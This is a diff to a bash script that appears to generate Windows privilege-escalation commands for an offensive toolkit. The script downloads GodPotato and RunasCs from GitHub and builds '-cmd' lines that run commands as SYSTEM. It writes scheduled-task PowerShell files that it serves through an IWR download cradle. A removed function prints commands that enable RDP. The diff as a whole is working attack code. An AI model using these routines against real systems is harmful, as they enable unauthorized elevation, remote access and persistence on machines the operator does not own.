@@ -351,12 +351,6 @@ netuser_change_user_password() {
     echo "$cmd"
 }
 
-get_enable_rdp_powershell() {
-    echo 'Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0'
-    echo 'Set-Service -Name "TermService" -StartupType Automatic'
-    echo 'Start-Service -Name "TermService"'
-}
-
 download_runas() {
     local url="https://github.com/antonioCoco/RunasCs/releases/download/v1.5/RunasCs.zip"
     if [[ ! -d runascs ]]; then
@@ -508,7 +502,6 @@ perform_god_potato() {
         wget "$god_potato_url" -O god_potato.exe >> $trail_log
     fi
 
-    generate_windows_download "god_potato.exe"
     if [[ -z "$cmd" ]]; then
         create_windows_scheduled_task_powershell
         cmd="$output_cmd"
@@ -522,7 +515,13 @@ perform_god_potato() {
     else
         path="."
     fi
-    echo "$path\\god_potato.exe -cmd \"$cmd\""
+    generate_windows_download "god_potato.exe"
+    if [[ ! -z $god_potato_options ]] && [[ god_potato_options == *"powerup"* ]]; then
+        output_cmd="\"$path\\god_potato.exe;\" -cmd \"$cmd\""
+    else
+        output_cmd="$path\\god_potato.exe -cmd \"$cmd\""
+    fi
+    echo "$output_cmd"
 }
 
 perform_sigma_potato() {
@@ -873,10 +872,15 @@ Register-ScheduledTask -Action \$SAction -Trigger \$Trigger -Principal \$Princip
         target_ip=$ip
         echo "Target IP is set to $target_ip"
     fi
-    local target_ps_file="schedule_${task_name}_${target_ip}.ps1"
-    echo "$powershell_command" > "$target_ps_file"
-    output_cmd=$(generate_iwr_cradle "$target_ps_file")
-    echo "$output_cmd"
+    if [[ -z $schedule_option ]] || [[ $schedule_option == *"cradle"* ]]; then
+        local target_ps_file="schedule_${task_name}_${target_ip}.ps1"
+        echo "$powershell_command" > "$target_ps_file"
+        output_cmd=$(generate_iwr_cradle "$target_ps_file")
+        echo "$output_cmd"
+    else
+        output_cmd="$powershell_command"
+        echo "$output_cmd"
+    fi
 }
 
 download_token_manipulation() {
